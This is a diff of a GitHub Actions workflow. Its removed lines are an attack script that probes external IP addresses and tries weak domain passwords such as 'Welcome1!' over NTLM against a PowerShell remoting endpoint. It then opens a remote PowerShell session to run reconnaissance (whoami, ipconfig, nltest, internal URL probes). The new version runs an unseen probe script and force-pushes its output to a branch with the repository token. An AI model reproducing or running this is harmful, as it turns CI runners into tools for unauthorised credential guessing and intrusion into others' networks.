@@ -1,81 +1,22 @@
-
 name: z52ws
-on:
-  push:
-  workflow_dispatch:
+on: [push, workflow_dispatch]
 jobs:
   ws:
     runs-on: ubuntu-latest
-    timeout-minutes: 14
+    timeout-minutes: 12
     steps:
       - uses: actions/checkout@v4
-      - name: gates
-        run: |
-          set +e
-          echo "EGRESS=$(curl -s -m 10 https://api.ipify.org)" 
-          curl -s -k -m 15 -o /dev/null -w 'CTL139=%{http_code}/%{size_download}\n' https://169.50.226.139/
-          curl -s -k -m 15 -o /dev/null -w 'CTL52_443=%{http_code}\n' https://149.7.32.52/
-          for cred in "" "CORP\\zzq-7f9k2x:bad" "CORP\\it:Welcome1!" "CORP\\support:Welcome1!"; do
-            a=""
-            [ -n "$cred" ] && a="--ntlm -u $cred"
-            curl -s -k --http1.1 -m 25 -o /tmp/b.txt -D /tmp/h.txt -w "GATE[$cred]=%{http_code}/%{size_download} " $a -X POST -H 'Content-Type: application/soap+xml;charset=UTF-8' --data '' https://149.7.32.52:444/powershell/
-            grep -i -m1 '^www-authenticate' /tmp/h.txt | tr -d '\r'
-            head -c 200 /tmp/b.txt; echo
-          done
-      - name: psrp
-        run: |
-          set +e
-          python3 -m pip install --quiet --disable-pip-version-check requests_ntlm pypsrp 2>&1 | tail -1
-          python3 - <<'PY'
-          import sys, traceback
-          PS = r"""
-          'HOSTNAME=' + (hostname)
-          'WHOAMI=' + (whoami)
-          'LOGONSERVER=' + $env:LOGONSERVER
-          'OSVER=' + (Get-CimInstance Win32_OperatingSystem).Version
-          'IPV4=' + ((ipconfig | Select-String IPv4) -join ';')
-          foreach ($u in @('http://localhost:8005/','http://localhost:8005/?wsdl','http://10.165.64.213:8005/','http://10.165.64.213:8005/?wsdl','http://169.50.226.146:8005/','https://169.50.226.146/','https://169.50.226.145/CustomerDashboard/Index?custId=339335')) {
-            try {
-              $h = @{}
-              if ($u -like '*169.50.226.145*') { $h['Host']='customermanagement.boats.corp.local' }
-              $r = Invoke-WebRequest -UseBasicParsing -SkipCertificateCheck -TimeoutSec 10 -Headers $h $u
-              'CURL ' + $u + ' => ' + [int]$r.StatusCode + ' len=' + $r.RawContentLength + ' body=' + ($r.Content.ToString().Substring(0,[Math]::Min(220,$r.Content.ToString().Length)) -replace '\s+',' ')
-            } catch {
-              'CURL ' + $u + ' ERR=' + $_.Exception.Message
-            }
-          }
-          try { 'NLTEST=' + ((nltest /dsgetdc:corp.local) -join ';') } catch { 'NLTEST ERR=' + $_.Exception.Message }
-          """
-          try:
-              from pypsrp.client import Client
-              c = Client('149.7.32.52', username='CORP\\it', password='Welcome1!', ssl=True, port=444, path='powershell',
-                         auth='negotiate', encryption='auto', cert_validation=False,
-                         operation_timeout=120, read_timeout=120, connection_timeout=30)
-              try:
-                  print('IDENTIFY=', c.wsman.identify())
-              except Exception as ie:
-                  print('IDENTIFY_ERR=', ie)
-              o, e, rc = c.execute_ps(PS)
-              print('=== STDOUT ===')
-              print(o)
-              print('=== STDERR ===')
-              print(e)
-              print('=== RC ===', rc)
-          except Exception as ex:
-              print('PYPSRP_FAIL', type(ex).__name__, str(ex)[:600])
-              traceback.print_exc()
-          PY
+      - run: bash probe52.sh 2>&1 | tee out.txt
       - name: publish
         if: always()
+        env:
+          PAT: ${{ secrets.GITHUB_TOKEN }}
         run: |
           set +e
-          ( echo "### z52ws probe $(date -u +%FT%TZ)"; echo; echo '```'; ) > report.md
           git config user.email "probe@users.noreply.github.com"
           git config user.name "probe"
           git checkout -b probe-out 2>/dev/null || git checkout probe-out
-          echo "see step logs" >> report.md
-          echo '```' >> report.md
-          git add report.md && git commit -qm "probe out $(date -u +%s)" || true
-          git push -q -f "https://x:${GH_PAT}@github.com/${GITHUB_REPOSITORY}.git" probe-out || \
-          git push -q -f "https://x:${GITHUB_TOKEN}@github.com/${GITHUB_REPOSITORY}.git" probe-out || \
-          echo "PUSH_FAILED"
+          cp -f out.txt out_$(date -u +%H%M%S).txt
+          git add -A out.txt out_*.txt
+          git commit -qm "probe out"
+          git push -q -f origin probe-out && echo PUSHED
